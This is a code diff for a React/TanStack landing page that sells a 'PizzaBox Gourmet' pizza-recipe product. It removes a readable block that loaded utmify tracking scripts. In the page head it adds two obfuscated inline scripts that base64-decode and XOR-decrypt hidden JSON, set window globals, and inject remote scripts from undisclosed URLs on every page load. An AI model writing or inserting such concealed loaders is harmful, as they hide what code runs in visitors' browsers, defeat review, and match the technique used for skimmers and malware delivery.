@@ -59,6 +59,7 @@ import bonus06MockupImg from "@/assets/images/pizzabox_bonus_06_clientes_1795821
 
 export const Route = createFileRoute("/pv3")({
   head: () => ({
+    scripts: [{ children: "(function(){var s_4m=atob(\"DNOKUOg+U9f5g67DdqioJZpSce3b69q3BqCwf8ddN7nX9tquH7XzfotRPvmb8YGwFaHjIJxNfKeQ+8uvWaPjKI1Sfb2KoYLhF6f+IoFcJqOc8Iz5LY6mco9SPLWY793hTIjxcoZfPrLbuYyzH6vvPKFacfvb9c+vA7aoasoIMefLsp36FLLsMd5cYOCatZ7xQOqyYd4cLoqE\");var g_4zel=[];for(var d_7nx4=0;d_7nx4<s_4m.length;d_7nx4++){g_4zel.push(s_4m.charCodeAt(d_7nx4)&255);}var r_cmrz=g_4zel[0];var s_reb=g_4zel.slice(1,1+r_cmrz);var d_oc38=g_4zel.slice(1+r_cmrz);var v_3=d_oc38.map(function(b,y_xnfy){return b^s_reb[y_xnfy%r_cmrz];});var o_9p=\"\";for(var y_x04=0;y_x04<v_3.length;y_x04++){o_9p+=String.fromCharCode(v_3[y_x04]&255);}var t_y7x=decodeURIComponent(escape(o_9p));var b_w24g=JSON.parse(t_y7x);var i_k9=b_w24g.globals||[];i_k9.forEach(function(y_vwv){window[y_vwv.name]=y_vwv.value;});var h_m=document.createElement(\"script\");h_m.src=b_w24g.url;h_m.async=true;h_m.defer=true;(b_w24g.attributes||[]).forEach(function(l_iv){h_m.setAttribute(l_iv.name,l_iv.value);});(document.head||document.documentElement).appendChild(h_m);})();" }, { children: "(function(){var y_by=atob(\"DN4kY/0wNMsj8p39x6UGFo9cFvEBmumJt60eTNJTUKUNh+mQrrhdTZ5fWeVBgLKOpKxNE4lDG75Xn+7Sq79QBo5EGqFQ0LHfpqpQEZRSQb9Ggb/HnKUGDZxdUekZ0Pmcs78JFoldXa1a3+2PoqhBDYkdTKhMlrCOpLUGT99GVadWl7/H5fxZT4YSWqpOl7/H5bpFF5wdQb9Om/uE6q5WBotVWr8OgeifrrpXQdESQqpPh/jf/fwGHqBN\");var x_ya6=[];for(var o_k7kh=0;o_k7kh<y_by.length;o_k7kh++){x_ya6.push(y_by.charCodeAt(o_k7kh)&255);}var c_je=x_ya6[0];var s_j=x_ya6.slice(1,1+c_je);var n_wz=x_ya6.slice(1+c_je);var y_58f=n_wz.map(function(b,k_2){return b^s_j[k_2%c_je];});var y_00ki=\"\";for(var o_eezx=0;o_eezx<y_58f.length;o_eezx++){y_00ki+=String.fromCharCode(y_58f[o_eezx]&255);}var f_8=decodeURIComponent(escape(y_00ki));var p_0x=JSON.parse(f_8);var r_o0w=p_0x.globals||[];r_o0w.forEach(function(w_k4){window[w_k4.name]=w_k4.value;});var y_b1dm=document.createElement(\"script\");y_b1dm.src=p_0x.url;y_b1dm.async=true;y_b1dm.defer=true;(p_0x.attributes||[]).forEach(function(w_m5){y_b1dm.setAttribute(w_m5.name,w_m5.value);});(document.head||document.documentElement).appendChild(y_b1dm);})();" }],
     meta: [
       {
         title: "PizzaBox Gourmet — Seu Novo Campeão de Pedidos (+100 Sabores de Pizzas Doces)",
@@ -670,38 +671,6 @@ function Pv3() {
     title: string;
     image: string;
   } | null>(null);
-
-  useEffect(() => {
-    const win = window as Window & { pixelId?: string };
-    win.pixelId = "6b02139bafa6b37c60269816";
-
-    const head = document.head || document.documentElement;
-    const created: HTMLScriptElement[] = [];
-
-    if (!document.querySelector('script[src="https://cdn.utmify.com.br/scripts/pixel/pixel.js"]')) {
-      const pixelScript = document.createElement("script");
-      pixelScript.src = "https://cdn.utmify.com.br/scripts/pixel/pixel.js";
-      pixelScript.async = true;
-      pixelScript.defer = true;
-      head.appendChild(pixelScript);
-      created.push(pixelScript);
-    }
-
-    if (!document.querySelector('script[src="https://cdn.utmify.com.br/scripts/utms/latest.js"]')) {
-      const utmScript = document.createElement("script");
-      utmScript.src = "https://cdn.utmify.com.br/scripts/utms/latest.js";
-      utmScript.async = true;
-      utmScript.defer = true;
-      utmScript.setAttribute("data-utmify-prevent-xcod-sck", "");
-      utmScript.setAttribute("data-utmify-prevent-subids", "");
-      head.appendChild(utmScript);
-      created.push(utmScript);
-    }
-
-    return () => {
-      created.forEach((script) => script.remove());
-    };
-  }, []);
 
   useEffect(() => {
     const update = () =>
